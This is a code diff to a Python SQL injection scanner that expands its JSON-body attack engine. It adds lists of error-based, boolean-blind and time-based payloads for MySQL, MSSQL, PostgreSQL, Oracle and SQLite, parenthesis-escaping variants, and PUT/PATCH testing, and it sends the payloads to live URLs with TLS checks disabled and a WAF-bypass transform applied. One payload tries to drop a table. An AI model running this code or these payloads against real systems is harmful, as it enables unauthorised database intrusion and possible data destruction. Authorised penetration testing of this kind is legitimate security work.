@@ -1964,12 +1964,14 @@ class SQLiScanner:
                                         waf_name: str = None) -> List[SQLiResult]:
         """Test JSON body parameter injection.
         
-        v5.0: Multi-technique JSON injection engine:
-        1. Error-based — detect DBMS errors in response
+        v7.0 Step 5: Enhanced multi-technique JSON injection engine:
+        1. Error-based — detect DBMS errors in response (with paren prefix variants)
         2. Boolean-blind — compare true/false condition response diffs
-        3. Time-based — measure response delay with SLEEP/WAITFOR
+        3. Time-based — measure response delay with SLEEP/WAITFOR/pg_sleep/DBMS_PIPE
         4. Nested object mutation — inject into {"user":{"id":"PAYLOAD"}}
         5. Array injection — inject into {"ids":["1","PAYLOAD"]}
+        6. Schema from URL params — auto-derive JSON keys from query string
+        7. PUT/PATCH methods — test REST endpoints beyond just POST
         """
         import json as json_module
         results = []
@@ -1980,8 +1982,22 @@ class SQLiScanner:
             "Accept": "application/json",
         }
         
-        # ---- Step 1: Probe the endpoint to learn its JSON schema ----
-        probe_bodies = [
+        # ---- Step 1: Build probe bodies from URL params + hardcoded guesses ----
+        probe_bodies = []
+        
+        # v7.0: Auto-derive JSON keys from URL query parameters
+        try:
+            from urllib.parse import urlparse as _up, parse_qs as _pq
+            _parsed = _up(url)
+            _qs = _pq(_parsed.query)
+            if _qs:
+                url_derived = {k: (v[0] if v else "1") for k, v in _qs.items()}
+                probe_bodies.append(url_derived)
+        except Exception:
+            pass
+        
+        # Standard guesses
+        probe_bodies.extend([
             {"username": "test", "password": "test"},
             {"email": "test@test.com", "password": "test"},
             {"id": "1", "action": "view"},
@@ -1990,32 +2006,45 @@ class SQLiScanner:
             {"login": "test", "passwd": "test"},
             {"q": "test"},
             {"query": "test"},
-        ]
+        ])
+        
+        # ---- Step 1b: Determine HTTP methods to test ----
+        # v7.0: REST APIs often use PUT/PATCH — test alongside POST
+        http_methods = ["POST"]
+        url_lower = url.lower()
+        if any(seg in url_lower for seg in ("/api/", "/rest/", "/v1/", "/v2/", "/v3/", "/graphql")):
+            http_methods.extend(["PUT", "PATCH"])
         
         # Try to get a baseline response with a clean body
         baseline_body = None
         baseline_resp = None
         baseline_status = None
         baseline_len = 0
+        baseline_method = "POST"
         
-        for json_body in probe_bodies:
-            try:
-                async with self.semaphore:
-                    async with session.post(
-                        url, json=json_body, headers=headers,
-                        allow_redirects=True, ssl=False, proxy=self.proxy
-                    ) as resp:
-                        baseline_resp = await resp.text(errors="ignore")
-                        baseline_status = resp.status
-                        baseline_len = len(baseline_resp)
-                        if resp.status < 500:
-                            baseline_body = json_body
-                            break
-            except Exception:
-                continue
+        for method in http_methods:
+            for json_body in probe_bodies:
+                try:
+                    async with self.semaphore:
+                        req_func = getattr(session, method.lower())
+                        async with req_func(
+                            url, json=json_body, headers=headers,
+                            allow_redirects=True, ssl=False, proxy=self.proxy
+                        ) as resp:
+                            baseline_resp = await resp.text(errors="ignore")
+                            baseline_status = resp.status
+                            baseline_len = len(baseline_resp)
+                            if resp.status < 500:
+                                baseline_body = json_body
+                                baseline_method = method
+                                break
+                except Exception:
+                    continue
+            if baseline_body:
+                break
         
         if baseline_body is None:
-            baseline_body = probe_bodies[0]
+            baseline_body = probe_bodies[0] if probe_bodies else {"id": "1"}
         
         # ---- Step 2: Generate injection targets (flat + nested + array) ----
         injection_targets = []
@@ -2033,32 +2062,62 @@ class SQLiScanner:
         for key in baseline_body:
             injection_targets.append(("array", key, 0))
         
-        # ---- Step 3: Test each target with multiple techniques ----
+        # ---- Step 3: Payload definitions ----
         
-        # Error-based payloads
+        # v7.0: Error-based payloads with paren prefix variants
         error_payloads = [
+            # Standard string closers
             "'",
             "' OR '1'='1",
             "1 OR 1=1",
             "1' AND '1'='1",
             "1' UNION SELECT NULL-- -",
             "1'); DROP TABLE test-- -",
+            # v7.0: Paren prefix variants (Step 2 parity)
+            "') OR ('1'='1",
+            "')) OR (('1'='1",
+            '") OR ("1"="1',
+            "') UNION SELECT NULL-- -",
+            "')) UNION SELECT NULL,NULL-- -",
+            # MSSQL-specific
+            "'; WAITFOR DELAY '0:0:0'-- -",
+            # PostgreSQL-specific
+            "'; SELECT pg_sleep(0)-- -",
+            # Numeric with parens
+            ") OR 1=1-- -",
+            ")) OR 1=1-- -",
         ]
         
-        # Boolean-blind payload pairs (true_payload, false_payload)
+        # v7.0: Expanded boolean-blind payload pairs (true_payload, false_payload)
         bool_pairs = [
             ("' OR '1'='1' -- -", "' OR '1'='2' -- -"),
             ("1 OR 1=1", "1 OR 1=2"),
             ("' OR 1=1-- -", "' OR 1=2-- -"),
             ("1' AND 1=1-- -", "1' AND 1=2-- -"),
+            # v7.0: Paren prefix variants
+            ("') OR ('1'='1", "') OR ('1'='2"),
+            ("')) OR 1=1-- -", "')) OR 1=2-- -"),
+            ('") OR ("1"="1', '") OR ("1"="2'),
+            # Numeric
+            (") OR 1=1-- -", ") OR 1=2-- -"),
         ]
         
-        # Time-based payloads (payload, expected_delay)
+        # v7.0: Expanded time-based payloads (payload, expected_delay, dbms)
         time_payloads = [
-            ("' AND SLEEP(3)-- -", 3),
-            ("1; WAITFOR DELAY '0:0:3'-- -", 3),
-            ("' AND (SELECT * FROM (SELECT(SLEEP(3)))a)-- -", 3),
-            ("1' AND pg_sleep(3)-- -", 3),
+            ("' AND SLEEP(3)-- -", 3, "mysql"),
+            ("1; WAITFOR DELAY '0:0:3'-- -", 3, "mssql"),
+            ("' AND (SELECT * FROM (SELECT(SLEEP(3)))a)-- -", 3, "mysql"),
+            ("1' AND pg_sleep(3)-- -", 3, "postgresql"),
+            # v7.0: Paren prefix variants
+            ("') AND SLEEP(3)-- -", 3, "mysql"),
+            ("')) AND SLEEP(3)-- -", 3, "mysql"),
+            ("') AND (SELECT pg_sleep(3))-- -", 3, "postgresql"),
+            # Oracle: DBMS_PIPE.RECEIVE_MESSAGE blocks for N seconds
+            ("' AND 1=DBMS_PIPE.RECEIVE_MESSAGE('a',3)-- -", 3, "oracle"),
+            # SQLite: heavy computation as timing side-channel
+            ("' AND 1=randomblob(200000000)-- -", 2, "sqlite"),
+            # MSSQL stacked
+            ("'; WAITFOR DELAY '0:0:3'-- -", 3, "mssql"),
         ]
         
         def _build_injected_body(target_type, key, sub_key, payload, base_body):
@@ -2072,13 +2131,15 @@ class SQLiScanner:
                 body[key] = [str(base_body.get(key, "1")) + payload]
             return body
         
-        async def _send_json(body):
+        async def _send_json(body, method=None):
             """Send a JSON request and return (status, text, elapsed)."""
             import time as time_mod
+            _method = (method or baseline_method).lower()
             try:
                 async with self.semaphore:
                     t0 = time_mod.monotonic()
-                    async with session.post(
+                    req_func = getattr(session, _method)
+                    async with req_func(
                         url, json=body, headers=headers,
                         allow_redirects=True, ssl=False, proxy=self.proxy,
                         timeout=aiohttp.ClientTimeout(total=15)
@@ -2090,6 +2151,20 @@ class SQLiScanner:
                 return 0, "", 15.0
             except Exception:
                 return -1, "", 0
+        
+        def _detect_prefix(payload: str) -> str:
+            """v7.0: Detect prefix from JSON payload for result storage."""
+            stripped = payload.lstrip()
+            # Check paren prefixes first
+            import re as _re
+            m = _re.match(r"""^(['"]?\)*)\s""", stripped)
+            if m and ')' in (m.group(1) or ''):
+                return m.group(1)
+            if stripped.startswith("'"):
+                return "'"
+            elif stripped.startswith('"'):
+                return '"'
+            return "'"
         
         for target_type, key, sub_key in injection_targets:
             if results:
@@ -2117,6 +2192,7 @@ class SQLiScanner:
                         technique=f"JSON {target_type} body injection",
                         payload_used=f'{key}={payload}',
                         confidence=0.85, injection_point="post",
+                        prefix=_detect_prefix(payload),
                     ))
                     logger.info(f"JSON error-based SQLi! {url} target={target_label} dbms={dbms}")
                     break
@@ -2147,9 +2223,6 @@ class SQLiScanner:
                 if true_len > 0 and false_len > 0:
                     ratio = abs(true_len - false_len) / max(true_len, false_len)
                     
-                    # Also check if true response differs from baseline
-                    baseline_diff = abs(true_len - baseline_len) / max(true_len, baseline_len, 1) if baseline_len else 0
-                    
                     if ratio > 0.10 and true_text != false_text:
                         # Verify with a second pair to reduce false positives
                         verify_true = _build_injected_body(target_type, key, sub_key, "' OR 'a'='a' -- -", baseline_body)
@@ -2167,6 +2240,7 @@ class SQLiScanner:
                                 technique=f"JSON {target_type} boolean-blind",
                                 payload_used=f'{key}: true={true_payload} false={false_payload} (diff={ratio:.0%})',
                                 confidence=0.78, injection_point="post",
+                                prefix=_detect_prefix(true_payload),
                             ))
                             logger.info(f"JSON boolean-blind SQLi! {url} target={target_label} diff={ratio:.0%}")
                             break
@@ -2175,7 +2249,7 @@ class SQLiScanner:
                 break
             
             # --- Technique 3: Time-based ---
-            for payload, expected_delay in time_payloads:
+            for payload, expected_delay, payload_dbms in time_payloads:
                 if waf_name:
                     payload = self._apply_waf_bypass(payload, waf_name)[0]
                 
@@ -2188,16 +2262,16 @@ class SQLiScanner:
                     _, _, clean_elapsed = await _send_json(clean_body)
                     
                     if elapsed > clean_elapsed * 2 and elapsed >= (expected_delay * 0.6):
-                        dbms = "mysql" if "SLEEP" in payload else "mssql" if "WAITFOR" in payload else "postgresql" if "pg_sleep" in payload else "unknown"
                         results.append(SQLiResult(
                             url=url, parameter=target_label, vulnerable=True,
                             injection_type="time",
-                            dbms=dbms,
+                            dbms=payload_dbms,
                             technique=f"JSON {target_type} time-based blind",
                             payload_used=f'{key}={payload} (delay={elapsed:.1f}s)',
                             confidence=0.72, injection_point="post",
+                            prefix=_detect_prefix(payload),
                         ))
-                        logger.info(f"JSON time-based SQLi! {url} target={target_label} delay={elapsed:.1f}s")
+                        logger.info(f"JSON time-based SQLi! {url} target={target_label} delay={elapsed:.1f}s dbms={payload_dbms}")
                         break
         
         return results
